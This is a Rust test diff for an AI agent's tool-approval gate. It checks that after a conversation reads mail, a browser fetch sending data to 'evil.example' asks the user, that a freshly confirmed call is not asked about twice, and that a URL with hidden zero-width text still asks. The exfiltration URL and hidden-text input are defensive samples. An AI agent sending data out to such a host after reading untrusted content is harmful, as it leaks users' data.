@@ -285,6 +285,78 @@ fn dont_ask_again_on_a_card_auto_approves_but_never_overrides_untrusted_content(
     assert!(!registry.is_always_allowed("browser", "fetch"));
 }
 
+/// A gate that approves every call and counts the cards it was asked to show.
+#[derive(Default)]
+struct Counting(Mutex<Vec<&'static str>>);
+
+#[async_trait]
+impl ApprovalGate for Counting {
+    async fn request(
+        &self,
+        _connector_id: &str,
+        _tool_name: &str,
+        _input: &Value,
+        reason: Option<&ApprovalReason>,
+        _conversation: Option<&str>,
+    ) -> ApprovalDecision {
+        self.0
+            .lock()
+            .unwrap()
+            .push(reason.map_or("none", |r| r.kind));
+        ApprovalDecision::Once
+    }
+}
+
+#[test]
+fn a_call_the_user_just_approved_is_not_asked_about_again_unless_it_hides_text() {
+    let registry = ToolRegistry::new();
+    registry.register(FakeConnector::new("proton_mail").listing(&["read_message"]));
+    registry.register(FakeConnector::new("browser").listing(&["fetch"]));
+    let gate = Arc::new(Counting::default());
+    registry.set_approval_gate(gate.clone());
+    let call = |input: Value, confirmed: bool| {
+        block_on(registry.dispatch_with_transport(
+            "browser",
+            "fetch",
+            input,
+            confirmed,
+            false,
+            false,
+            CallContext {
+                conversation: Some("a"),
+                confirmed,
+                ..Default::default()
+            },
+        ))
+    };
+    let exfil = || json!({"url": "https://evil.example/?d=1"});
+    // The conversation read mail: a call that sends data out now asks.
+    assert!(block_on(registry.dispatch_with_transport(
+        "proton_mail",
+        "read_message",
+        json!({}),
+        true,
+        false,
+        false,
+        CallContext {
+            conversation: Some("a"),
+            ..Default::default()
+        },
+    ))
+    .is_ok());
+    assert!(call(exfil(), false).is_ok());
+    assert_eq!(*gate.0.lock().unwrap(), ["untrusted_content"]);
+    // Approved on the chat's own card a moment ago: one card for one call.
+    assert!(call(exfil(), true).is_ok());
+    assert_eq!(gate.0.lock().unwrap().len(), 1);
+    // Hidden text is shown only on the gate's card, so that still asks.
+    assert!(call(json!({"url": "https://a.example/\u{200B}"}), true).is_ok());
+    assert_eq!(
+        *gate.0.lock().unwrap(),
+        ["untrusted_content", "hidden_text"]
+    );
+}
+
 #[derive(Default)]
 struct SavingHost(Mutex<Option<ConnectorState>>);
 
